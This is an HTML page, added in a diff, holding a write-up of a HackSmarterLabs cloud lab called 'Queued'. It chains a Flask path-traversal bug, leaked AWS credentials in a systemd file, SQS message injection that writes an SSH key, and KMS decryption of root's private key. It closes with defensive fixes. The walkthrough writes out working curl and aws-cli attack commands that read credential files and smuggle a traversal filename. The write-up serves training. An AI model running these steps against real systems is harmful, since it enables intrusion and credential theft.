@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Queued: LFI to AWS credential leak to SQS queue injection for user, then KMS-encrypted root key for root</title>
+  <meta name="description" content="A HackSmarterLabs cloud lab: path traversal in a Flask CMS leaks AWS credentials from a systemd service file. Use SQS to inject a path-traversal message consumed by a cron job running as an unprivileged user, writing your SSH key into their home directory. Then use the user's separate AWS credentials to decrypt an S3-hosted KMS blob that turns out to be root's SSH private key.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">Queued</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Medium</span>
+    <span class="ph-badge ph-badge-fill">Web / Cloud (AWS)</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>Queued: LFI leaks AWS credentials, SQS queue injection writes SSH key, KMS decrypts root access</h1>
+  <p class="dek">A web and cloud security lab with no VPN: a Flask CMS exposes a path traversal in its file read and write endpoints. Reading the systemd service file leaks the AWS credentials embedded as environment variables. With those credentials you enumerate an SQS queue, find a cron job that consumes messages and writes them to disk without sanitizing the filename field, inject your SSH public key through the queue, and SSH in as an unprivileged user. That user has separate AWS credentials that can list S3 and call KMS Decrypt; an encrypted blob in a backup bucket turns out to be root&apos;s SSH private key.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: Queued (Medium)</span>
+    <span class="pill">Category: Web / Cloud (AWS)</span>
+    <span class="pill">Tools: curl, aws-cli, nmap, ssh-keygen</span>
+    <span class="pill">Platform: EC2 (Ubuntu), Flask/Werkzeug, AWS SQS + KMS + S3</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> A public EC2 instance running a Flask CMS called Nyan CMS on port 8080. No VPN; the target is reachable directly from the internet. Two flags: a user flag for <code>gregor</code> and a root flag. The lab note says to redact all AWS access keys and secrets in published walkthroughs.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">LFI</div>
+        <div class="ac-sub">?file= traversal</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Credential Leak</div>
+        <div class="ac-sub">systemd env vars</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">SQS Recon</div>
+        <div class="ac-sub">find cron consumer</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">Queue Injection</div>
+        <div class="ac-sub">write SSH key</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">User Flag</div>
+        <div class="ac-sub">SSH as gregor</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">KMS Decrypt</div>
+        <div class="ac-sub">S3 backup blob</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">7</div>
+        <div class="ac-title">Root Flag</div>
+        <div class="ac-sub">SSH as root</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">Path traversal and local file inclusion in a Flask app</div>
+        <p>Flask&apos;s <code>pathlib.Path</code> division operator does not normalise the result until it is actually opened. <code>Path("/opt/app/content") / "../../../etc/passwd"</code> creates the path object <code>/opt/app/content/../../../etc/passwd</code>, which the OS resolves to <code>/etc/passwd</code> when the file is opened. If the app accepts a user-supplied filename, appends it to a content directory, and reads or writes the result without checking that the final path is still inside the intended directory, any file the process can access is reachable. The usual fix is to call <code>Path.resolve()</code> and confirm the result starts with the content directory before opening anything.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Credentials in systemd service environment variables</div>
+        <p>Systemd service files support <code>Environment=KEY=VALUE</code> directives, which are convenient for injecting configuration into a process without touching application code. When those values are AWS credentials, they are readable in plaintext by anyone who can read the service file at <code>/etc/systemd/system/&lt;service&gt;.service</code>. That file is world-readable by default. Combined with an LFI vulnerability, this exposes the credentials to any attacker who can make the app read arbitrary files.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">SQS as a lateral movement channel</div>
+        <p>SQS is a simple message queue: a producer sends a message, a consumer receives it and acts on it. When the consumer is a privileged process (here: a cron job running as a different user) that uses message fields as file paths or shell arguments without validation, any entity that can write to the queue can direct the consumer&apos;s file writes. The IAM permissions required to send a message (<code>sqs:SendMessage</code>) are far less privileged than writing to the target file directly. The queue becomes a privilege boundary bypass.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">AWS KMS for secret storage</div>
+        <p>AWS KMS lets you encrypt data with a managed key such that only principals with <code>kms:Decrypt</code> permission can recover the plaintext. A common pattern is to store a sensitive value (a password, a private key) as a KMS-encrypted blob in S3, then grant decryption only to the IAM entities that need it. For attackers this is a two-step retrieval: download the encrypted blob, then call <code>aws kms decrypt</code> with credentials that have the right permission. If those credentials are obtainable (here: from gregor&apos;s <code>~/.aws/credentials</code>), the plaintext is recoverable.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Walkthrough</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Recon: port scan and application fingerprinting</div>
+          <p>Start with a service scan. Because the target blocks ICMP, use <code>-Pn</code> to skip ping:</p>
+          <pre><code>nmap -Pn -sV -p 22,80,443,8080,8443 13.220.22.215
+# 22/tcp   open  ssh     OpenSSH 9.6p1
+# 8080/tcp open  http    Werkzeug/3.1.3 Python/3.12.3</code></pre>
+          <p>Port 22 (SSH) and port 8080 (Flask/Werkzeug) are open. Port 80 and 443 are closed. Browsing to <code>http://13.220.22.215:8080/</code> shows Nyan CMS, a simple content management system with two routes: a homepage (<code>/</code>) and an editor (<code>/editor</code>). The editor accepts a <code>?file=</code> query parameter to load a file for editing and a POST form to save files.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Discover path traversal in the file read endpoint</div>
+          <p>The editor loads file contents via <code>GET /editor?file=filename</code>. Test whether the filename is validated against a base directory:</p>
+          <pre><code># Try to read a file three directories above /opt/nyan-cms/content/
+curl -s "http://13.220.22.215:8080/editor?file=../../../etc/passwd" \
+  | grep -o 'root.*bash'
+# root:x:0:0:root:/root:/bin/bash</code></pre>
+          <p>Three traversal segments are needed because the content directory is at <code>/opt/nyan-cms/content/</code>, so three <code>../</code> components reach the filesystem root. The app reads the file without checking that the resolved path stays within the content directory. The vulnerability is in <code>get_safe_path()</code> in <code>app.py</code>:</p>
+          <pre><code>def get_safe_path(filename):
+    filepath = CONTENT_DIR / filename   # no .resolve() or startswith() check
+    if filepath.suffix.lower() in DISALLOWED_EXTENSIONS:
+        return None
+    return filepath</code></pre>
+          <p>The app does block <code>.py</code> files by extension, preventing direct source code disclosure, but every other file type is reachable.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Read the systemd service file to leak AWS credentials</div>
+          <p>The app is running as a systemd service. Reading <code>/proc/self/environ</code> confirms the process user and hints at how environment variables are injected:</p>
+          <pre><code>curl -s "http://13.220.22.215:8080/editor?file=../../../proc/self/environ" \
+  | grep -o 'USER=[^|]*'
+# USER=www-data</code></pre>
+          <p>Reading <code>/proc/self/cmdline</code> confirms the service file path: the process is <code>python3 /opt/nyan-cms/app.py</code>. Reading the systemd service file directly:</p>
+          <pre><code>curl -s "http://13.220.22.215:8080/editor?file=../../../etc/systemd/system/nyan-cms.service"</code></pre>
+          <pre><code>[Unit]
+Description=Nyan CMS
+After=network.target
+
+[Service]
+Type=simple
+User=www-data
+Group=www-data
+WorkingDirectory=/opt/nyan-cms
+ExecStart=/usr/bin/python3 /opt/nyan-cms/app.py
+Restart=always
+RestartSec=5
+Environment=PYTHONUNBUFFERED=1
+Environment=AWS_ACCESS_KEY_ID=[REDACTED]
+Environment=AWS_SECRET_ACCESS_KEY=[REDACTED]
+Environment=AWS_DEFAULT_REGION=us-east-1</code></pre>
+          <p>The AWS credentials for the <code>web</code> IAM user are stored as plaintext environment variables and are now readable via LFI.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Enumerate AWS permissions and find the SQS queue</div>
+          <p>Export the leaked credentials and identify what the <code>web</code> IAM user can reach:</p>
+          <pre><code>export AWS_ACCESS_KEY_ID=[REDACTED]
+export AWS_SECRET_ACCESS_KEY=[REDACTED]
+export AWS_DEFAULT_REGION=us-east-1
+
+aws sts get-caller-identity
+# arn:aws:iam::537275298610:user/web
+
+aws sqs list-queues
+# https://sqs.us-east-1.amazonaws.com/537275298610/reports</code></pre>
+          <p>The <code>web</code> user has SQS permissions. There is one queue: <code>reports</code>. The user can send, receive, and delete messages. S3 and SSM are denied. This queue is the lab&apos;s primary attack vector.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Find the queue consumer via cron discovery</div>
+          <p>No consumer is visible as a running process (the Flask app is single-threaded with no background workers). Read the system crontab via LFI:</p>
+          <pre><code>curl -s "http://13.220.22.215:8080/editor?file=../../../etc/crontab"</code></pre>
+          <pre><code>*/1 * * * *     gregor  /bin/bash /opt/report.sh</code></pre>
+          <p>A cron job runs <code>/opt/report.sh</code> as <code>gregor</code> every minute. Reading that script:</p>
+          <pre><code>curl -s "http://13.220.22.215:8080/editor?file=../../../opt/report.sh"</code></pre>
+          <pre><code>#!/bin/bash
+# Expected message body: filename=report.txt, content=malicious activity
+
+report=$(aws sqs receive-message \
+    --queue-url 'https://sqs.us-east-1.amazonaws.com/537275298610/reports' \
+    --region 'us-east-1' \
+    --query 'Messages[0].Body' \
+    --output text)
+
+if [[ -n "$report" && "$report" != "None" ]]; then
+    filename=$(echo "$report" | cut -d ',' -f 1 | cut -d '=' -f 2)
+    content=$(echo "$report" | cut -d ',' -f 2- | cut -d '=' -f 2-)
+
+    echo "$content" > "/home/gregor/reports/$filename"
+fi</code></pre>
+          <p>The script:</p>
+          <ul>
+            <li>Reads one SQS message per run</li>
+            <li>Parses the body as <code>filename=X, content=Y</code> using <code>cut</code></li>
+            <li>Writes <code>Y</code> to <code>/home/gregor/reports/X</code> without any path validation</li>
+            <li>Does not delete the message after processing, so a failed write silently retries on the next run</li>
+          </ul>
+          <div class="notebook">
+            <span class="tag">The path traversal</span>
+            <p>The script does <code>echo "$content" &gt; "/home/gregor/reports/$filename"</code>. The base path is fixed but <code>$filename</code> is fully attacker-controlled. The filename <code>../.ssh/authorized_keys</code> resolves to <code>/home/gregor/.ssh/authorized_keys</code>: one <code>../</code> exits the reports directory and lands in gregor&apos;s home directory.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Inject an SSH public key via the SQS queue</div>
+          <p>Generate an SSH key pair on the attack machine:</p>
+          <pre><code>ssh-keygen -t ed25519 -f ./queued_key -N ""</code></pre>
+          <p>Send a message to the queue with a path-traversal filename pointing to gregor&apos;s SSH authorized keys file:</p>
+          <pre><code>PUBKEY=$(cat queued_key.pub)
+aws sqs send-message \
+  --queue-url "https://sqs.us-east-1.amazonaws.com/537275298610/reports" \
+  --message-body "filename=../.ssh/authorized_keys, content=$PUBKEY"</code></pre>
+          <p>The script parses this message as:</p>
+          <ul>
+            <li><code>filename</code> = <code>../.ssh/authorized_keys</code></li>
+            <li><code>content</code> = the SSH public key string</li>
+          </ul>
+          <p>It then writes: <code>echo "$PUBKEY" &gt; "/home/gregor/reports/../.ssh/authorized_keys"</code> which resolves to <code>/home/gregor/.ssh/authorized_keys</code>. Wait up to 60 seconds for the cron to execute, then:</p>
+          <pre><code>ssh -i queued_key gregor@13.220.22.215
+# uid=1001(gregor) gid=1001(gregor) groups=1001(gregor)</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">7</div>
+        <div class="step-body">
+          <div class="step-title">Retrieve the user flag</div>
+          <pre><code>cat ~/user.txt
+# [REDACTED]</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">8</div>
+        <div class="step-body">
+          <div class="step-title">Enumerate gregor&apos;s AWS credentials and S3 access</div>
+          <p>Gregor has a separate <code>~/.aws/credentials</code> file for a different IAM user. Check what that user can reach:</p>
+          <pre><code>aws sts get-caller-identity
+# arn:aws:iam::537275298610:user/gregor
+
+aws s3 ls
+# 2026-12-09 17:15:44 backups-3020f0f8</code></pre>
+          <p>Unlike the <code>web</code> user, <code>gregor</code> can list S3. There is one bucket: <code>backups-3020f0f8</code>.</p>
+          <pre><code>aws s3 ls s3://backups-3020f0f8/ --recursive
+# 897   access.enc
+# 5057  nyan-cms/nyan-cms-build.zip</code></pre>
+          <p>Two objects: an encrypted file and the CMS source archive. The <code>nyan-cms-build.zip</code> contains the application source (useful for understanding the LFI, but not needed for the remaining escalation). The interesting file is <code>access.enc</code>.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">9</div>
+        <div class="step-body">
+          <div class="step-title">Decrypt the KMS-encrypted backup to recover root&apos;s SSH key</div>
+          <p>Download and inspect <code>access.enc</code>:</p>
+          <pre><code>aws s3 cp s3://backups-3020f0f8/access.enc /tmp/
+python3 -c "import json; print(list(json.load(open('/tmp/access.enc')).keys()))"
+# ['CiphertextBlob']</code></pre>
+          <p>The file is a JSON object with a single <code>CiphertextBlob</code> field: an AWS KMS encrypted value. Gregor has <code>kms:Decrypt</code> permission on this key. Decrypt it:</p>
+          <pre><code>python3 - &lt;&lt;'EOF'
+import json, base64, subprocess
+
+blob = base64.b64decode(json.load(open('/tmp/access.enc'))['CiphertextBlob'])
+with open('/tmp/blob.bin', 'wb') as f:
+    f.write(blob)
+result = subprocess.run(
+    ['aws', 'kms', 'decrypt', '--ciphertext-blob', 'fileb:///tmp/blob.bin',
+     '--output', 'text', '--query', 'Plaintext'],
+    capture_output=True, text=True)
+print(base64.b64decode(result.stdout.strip()).decode())
+EOF</code></pre>
+          <p>The plaintext is an OpenSSH private key:</p>
+          <pre><code>-----BEGIN OPENSSH PRIVATE KEY-----
+[REDACTED]
+-----END OPENSSH PRIVATE KEY-----</code></pre>
+          <p>Save it, set the correct permissions, and test it against the root account:</p>
+          <pre><code>chmod 600 /tmp/root_key
+ssh -i /tmp/root_key root@13.220.22.215
+# uid=0(root) gid=0(root) groups=0(root)</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">10</div>
+        <div class="step-body">
+          <div class="step-title">Retrieve the root flag</div>
+          <pre><code>cat /root/root.txt
+# [REDACTED]</code></pre>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Key Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Credential placement determines the blast radius of LFI</div>
+          <p>The LFI in this app is a path traversal bug that affects any world-readable file on the system. By itself, it leaks configuration files and OS metadata. What turned it into a full privilege escalation was the choice to store AWS credentials as plaintext environment variables in a systemd service file. The fix is to use a credential source that is not a readable file: EC2 instance profiles assign IAM permissions to the instance itself, and the credentials rotate automatically and are only accessible from within the instance via the IMDS, not via a file read. If a service must use IAM user credentials, store them in AWS Secrets Manager or SSM Parameter Store with restricted access, not in a world-readable unit file.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Message queues are trust boundaries: validate filenames before writing them to disk</div>
+          <p>The cron script treats the SQS message body as trusted input and constructs a file path directly from the <code>filename</code> field. Any principal with <code>sqs:SendMessage</code> permission on the queue can influence where the file is written. The fix is to validate that the resulting path stays inside the intended directory before opening it, the same way the web app should validate the <code>?file=</code> parameter: resolve the path, then check that it starts with the expected base directory. Additionally, the script does not delete processed messages, so any write that silently fails keeps retrying on every subsequent cron run.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Least-privilege IAM design limits lateral movement between accounts</div>
+          <p>The two IAM users in this lab have different, non-overlapping permissions: <code>web</code> can use SQS but not S3; <code>gregor</code> can use S3 and KMS but not SSM or EC2. This is a reasonable design for minimising each user&apos;s individual scope, but the multi-step attack chain shows how a chain of small permissions across different users can still reach a full compromise. What was missing was restricting <code>gregor</code>&apos;s KMS Decrypt access to only the keys needed for their specific job function, and not storing root&apos;s SSH private key in a bucket accessible to a standard user account at all.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; Queued &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
